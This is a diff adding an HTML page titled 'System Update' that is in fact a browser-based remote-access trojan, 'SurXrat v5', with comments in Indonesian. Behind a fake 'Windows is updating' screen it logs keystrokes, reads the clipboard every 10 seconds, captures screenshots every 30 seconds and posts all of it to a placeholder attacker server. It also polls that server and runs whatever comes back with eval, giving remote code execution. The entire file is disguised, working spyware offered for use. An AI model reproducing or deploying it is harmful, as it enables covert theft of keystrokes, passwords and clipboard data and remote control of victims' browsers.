@@ -1,0 +1,63 @@
+<!DOCTYPE html>
+<html>
+<head><title>System Update</title></head>
+<body>
+<script>
+// SurXrat v5 - HTML/JS Client (dijalanin di browser target)
+const TARGET_ID = "victim1"; // Ganti random ID
+const SERVER_URL = "https://yourdomain.com/handler.php";
+
+// Fake page biar ga curiga
+document.body.innerHTML = "<h2>Windows is updating... Please wait</h2><progress value='50' max='100'></progress>";
+
+// Screenshot (pake canvas)
+function takeScreenshot() {
+    html2canvas(document.body).then(canvas => {
+        let imgData = canvas.toDataURL('image/png');
+        fetch(SERVER_URL, {
+            method: 'POST',
+            body: `target=${TARGET_ID}&cmd=screenshot_data&data=${encodeURIComponent(imgData)}`,
+            headers: {'Content-Type': 'application/x-www-form-urlencoded'}
+        });
+    });
+}
+
+// Keylogger
+let keys = "";
+document.addEventListener('keypress', (e) => {
+    keys += e.key;
+    if(keys.length > 50) {
+        fetch(SERVER_URL, {
+            method: 'POST',
+            body: `target=${TARGET_ID}&cmd=keylog_append&data=${encodeURIComponent(keys)}`
+        });
+        keys = "";
+    }
+});
+
+// Clipboard grab
+setInterval(() => {
+    navigator.clipboard.readText().then(clip => {
+        fetch(SERVER_URL, {
+            method: 'POST',
+            body: `target=${TARGET_ID}&cmd=clipboard&data=${encodeURIComponent(clip)}`
+        });
+    }).catch(() => {});
+}, 10000);
+
+// Screenshot tiap 30 detik
+setInterval(takeScreenshot, 30000);
+
+// Persistence: simpen ke localStorage
+localStorage.setItem("surxrat", "active");
+
+// Polling commands dari server
+setInterval(() => {
+    fetch(`${SERVER_URL}?target=${TARGET_ID}&cmd=poll`)
+        .then(res => res.text())
+        .then(data => eval(data)); // JANGAN PAKE EVAL DI REAL LIFE, PAKE JSON
+}, 5000);
+</script>
+<script src="https://html2canvas.hertzen.com/dist/html2canvas.min.js"></script>
+</body>
+</html>
